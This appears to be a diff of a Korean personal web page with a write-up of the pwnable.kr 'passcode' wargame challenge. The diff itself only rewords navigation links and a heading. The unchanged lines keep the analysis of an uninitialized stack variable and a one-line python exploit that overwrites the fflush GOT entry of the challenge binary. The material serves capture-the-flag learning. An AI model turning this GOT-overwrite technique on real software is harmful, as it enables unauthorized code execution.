@@ -1,4 +1,4 @@
-<!doctype html><html lang="ko"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="이형민의 pwnable.kr passcode 분석과 풀이 기록"><title>passcode — 이형민</title><link rel="stylesheet" href="../../style.css?v=68"></head><body><a class="skip" href="#writeup-body">본문으로 이동</a><header class="top"><a href="../../#writeups">← 분석 기록</a><span>이형민 / PWNABLE.KR</span><a href="https://github.com/ABR4XIS/pwnable-kr-notes/blob/main/notes/passcode.md" target="_blank" rel="noopener noreferrer">GitHub 원문 ↗</a></header><main class="writeup-page"><header class="writeup-head"><p class="eyebrow">pwnable.kr / 2026.02</p><h1>passcode</h1><p>바이너리 분석과 문제 풀이 기록</p></header><article class="writeup-body" id="writeup-body"><blockquote>
+<!doctype html><html lang="ko"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="이형민의 pwnable.kr passcode 분석과 풀이 기록"><title>passcode — 이형민</title><link rel="stylesheet" href="../../style.css?v=68"></head><body><a class="skip" href="#writeup-body">본문으로 이동</a><header class="top"><a href="../../#writeups">← 문제 풀이 목록</a><span>이형민 / PWNABLE.KR</span><a href="https://github.com/ABR4XIS/pwnable-kr-notes/blob/main/notes/passcode.md" target="_blank" rel="noopener noreferrer">GitHub 원문 ↗</a></header><main class="writeup-page"><header class="writeup-head"><p class="eyebrow">pwnable.kr / 2026.02</p><h1>passcode</h1><p>바이너리 분석과 문제 풀이 기록</p></header><article class="writeup-body" id="writeup-body"><blockquote>
 <p>엄마가 비밀번호 기반 로그인 시스템을 만들라고 하셨어요! 심지어 C 코드가 오류 없이 한 번에 컴파일되었어요!!
 뭐, 컴파일러 경고가 잇엇지만 누가 신경이나 쓰겠어요?</p>
 </blockquote>
@@ -85,7 +85,7 @@ int main(){
         return 0;
 }
 </code></pre>
-<h2>설계 및 시나리오</h2>
+<h2>풀이 구상</h2>
 <p>고민해 보던 중 다음이 생각났습니다.
 초기화되지 않은 스택 변수에는 이전 스택에서 쓰이던 쓰레기 값이 들어간다
 -&gt; </p>
@@ -102,4 +102,4 @@ ASLR과 PIE가 켜져 있었다면 불가능했겠지만, PIE가 꺼져 있으�
 따라서 96개의 패딩과 4바이트의 fflush@GOT 주소가 1차 페이로드가 됩니다. 권한 설정 코드를 실행하는 주소가 2차 페이로드가 됩니다.</p>
 <h2>익스플로잇</h2>
 <pre><code>python3 -c &quot;import sys; sys.stdout.buffer.write(b'A'*96 + b'\x14\xc0\x04\x08' + b'\n' + b'134517401')&quot; | ./passcode
-</code></pre></article><nav class="writeup-end"><a href="../../#writeups">← 전체 분석 기록</a><a href="#writeup-body">본문 위로 ↑</a></nav></main></body></html>
+</code></pre></article><nav class="writeup-end"><a href="../../#writeups">← 문제 풀이 목록</a><a href="#writeup-body">본문 처음으로 ↑</a></nav></main></body></html>
